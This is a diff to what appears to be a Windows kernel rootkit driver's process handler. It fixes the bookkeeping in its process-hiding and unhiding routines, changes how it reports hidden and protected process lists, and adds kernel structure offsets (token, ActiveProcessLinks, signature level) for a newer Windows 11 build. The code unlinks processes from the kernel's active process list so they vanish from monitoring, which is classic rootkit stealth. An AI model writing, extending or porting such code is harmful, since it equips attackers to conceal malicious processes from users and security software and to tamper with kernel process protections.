@@ -126,7 +126,12 @@ NTSTATUS ProcessHandler::HideProcess(_In_ ULONG pid) {
 	}
 	__except (EXCEPTION_EXECUTE_HANDLER) {
 		status = GetExceptionCode();
-		RemoveListEntry(&hiddenProcesses, &entry);
+		auto finder = [](const HiddenProcessEntry* item, ULONG searchedPid) {
+			return item->Pid == searchedPid;
+		};
+		HiddenProcessEntry* trackedEntry = ExtractListEntry<ProcessList, HiddenProcessEntry, ULONG>(
+			&hiddenProcesses, pid, finder);
+		FreeVirtualMemory(trackedEntry);
 	}
 	ExReleasePushLockExclusive(listLock);
 	ObDereferenceObject(targetProcess);
@@ -154,11 +159,6 @@ NTSTATUS ProcessHandler::UnhideProcess(_In_ ULONG pid) {
 
 	if (!IsValidPid(pid))
 		return STATUS_INVALID_PARAMETER;
-	entryToRestore = FindListEntry<ProcessList, HiddenProcessEntry, ULONG>(this->hiddenProcesses, pid, finder);
-
-	if (!entryToRestore)
-		return STATUS_NOT_FOUND;
-
 	ULONG activeProcessLinkListOffset = GetActiveProcessLinksOffset();
 	ULONG lockOffset = GetProcessLockOffset();
 
@@ -169,6 +169,11 @@ NTSTATUS ProcessHandler::UnhideProcess(_In_ ULONG pid) {
 
 	if (!NT_SUCCESS(status))
 		return status;
+	entryToRestore = ExtractListEntry<ProcessList, HiddenProcessEntry, ULONG>(&hiddenProcesses, pid, finder);
+	if (!entryToRestore) {
+		ObDereferenceObject(targetProcess);
+		return STATUS_NOT_FOUND;
+	}
 
 	PLIST_ENTRY processListEntry = reinterpret_cast<PLIST_ENTRY>(reinterpret_cast<ULONG_PTR>(targetProcess) + activeProcessLinkListOffset);
 
@@ -181,9 +186,8 @@ NTSTATUS ProcessHandler::UnhideProcess(_In_ ULONG pid) {
 	ExReleasePushLockExclusive(listLock);
 	ObDereferenceObject(targetProcess);
 	
-	status = RemoveListEntry<ProcessList, HiddenProcessEntry>(&hiddenProcesses, entryToRestore) ? STATUS_SUCCESS : STATUS_UNSUCCESSFUL;
-
-	return status;
+	FreeVirtualMemory(entryToRestore);
+	return STATUS_SUCCESS;
 }
 
 /*
@@ -443,7 +447,7 @@ void ProcessHandler::ClearProcessList(_In_ ProcessType type) {
 * @bool										-- Whether the operation was successful or not.
 */
 _IRQL_requires_max_(APC_LEVEL)
-bool ProcessHandler::ListProtectedProcesses(_Inout_ IoctlProcessList* processList) {
+bool ProcessHandler::ListProtectedProcesses(_Inout_ IoctlProcessList* processList, _In_ KPROCESSOR_MODE outputMode) {
 	PLIST_ENTRY currentEntry = nullptr;
 	SIZE_T count = 0;
 
@@ -460,7 +464,7 @@ bool ProcessHandler::ListProtectedProcesses(_Inout_ IoctlProcessList* processLis
 		processList->Count = protectedProcesses.Count;
 		return true;
 	}
-	MemoryGuard guard(processList->Processes, static_cast<ULONG>(sizeof(ULONG) * protectedProcesses.Count), UserMode);
+	MemoryGuard guard(processList->Processes, static_cast<ULONG>(sizeof(ULONG) * protectedProcesses.Count), outputMode);
 
 	if (!guard.IsValid())
 		return false;
@@ -470,8 +474,9 @@ bool ProcessHandler::ListProtectedProcesses(_Inout_ IoctlProcessList* processLis
 		currentEntry = currentEntry->Flink;
 		ProtectedProcessEntry* item = CONTAINING_RECORD(currentEntry, ProtectedProcessEntry, Entry);
 
-		if (item)
-			processList->Processes[count] = item->Pid;
+		if (item && !NT_SUCCESS(WriteProcessMemory(&item->Pid, PsGetCurrentProcess(),
+			&processList->Processes[count], sizeof(item->Pid), KernelMode, false, false)))
+			return false;
 		count++;
 	}
 
@@ -490,7 +495,7 @@ bool ProcessHandler::ListProtectedProcesses(_Inout_ IoctlProcessList* processLis
 * @bool										-- Whether the operation was successful or not.
 */
 _IRQL_requires_max_(APC_LEVEL)
-bool ProcessHandler::ListHiddenProcesses(_Inout_ IoctlProcessList* processList) {
+bool ProcessHandler::ListHiddenProcesses(_Inout_ IoctlProcessList* processList, _In_ KPROCESSOR_MODE outputMode) {
 	PLIST_ENTRY currentEntry = nullptr;
 	SIZE_T count = 0;
 
@@ -507,7 +512,7 @@ bool ProcessHandler::ListHiddenProcesses(_Inout_ IoctlProcessList* processList) 
 		processList->Count = hiddenProcesses.Count;
 		return true;
 	}
-	MemoryGuard guard(processList->Processes, static_cast<ULONG>(sizeof(ULONG) * hiddenProcesses.Count), UserMode);
+	MemoryGuard guard(processList->Processes, static_cast<ULONG>(sizeof(ULONG) * hiddenProcesses.Count), outputMode);
 
 	if (!guard.IsValid())
 		return false;
@@ -517,10 +522,10 @@ bool ProcessHandler::ListHiddenProcesses(_Inout_ IoctlProcessList* processList) 
 		currentEntry = currentEntry->Flink;
 		HiddenProcessEntry* item = CONTAINING_RECORD(currentEntry, HiddenProcessEntry, Entry);
 
-		if (item)
-			processList->Processes[count] = item->Pid;
+		if (item && !NT_SUCCESS(WriteProcessMemory(&item->Pid, PsGetCurrentProcess(),
+			&processList->Processes[count], sizeof(item->Pid), KernelMode, false, false)))
+			return false;
 		count++;
-		currentEntry = currentEntry->Flink;
 	}
 
 	processList->Count = count;
@@ -560,6 +565,7 @@ ULONG ProcessHandler::GetTokenOffset() const {
 		break;
 	case WIN_11_24H2:
 	case WIN_11_25H2:
+	case WIN_11_26H2:
 		tokenOffset = 0x248;
 		break;
 	default:
@@ -604,6 +610,7 @@ ULONG ProcessHandler::GetActiveProcessLinksOffset() const {
 		break;
 	case WIN_11_24H2:
 	case WIN_11_25H2:
+	case WIN_11_26H2:
 		activeProcessLinks = 0x1d8;
 		break;
 	default:
@@ -653,6 +660,7 @@ ULONG ProcessHandler::GetSignatureLevelOffset() const {
 		break;
 	case WIN_11_24H2:
 	case WIN_11_25H2:
+	case WIN_11_26H2:
 		signatureLevelOffset = 0x5f8;
 		break;
 	default:
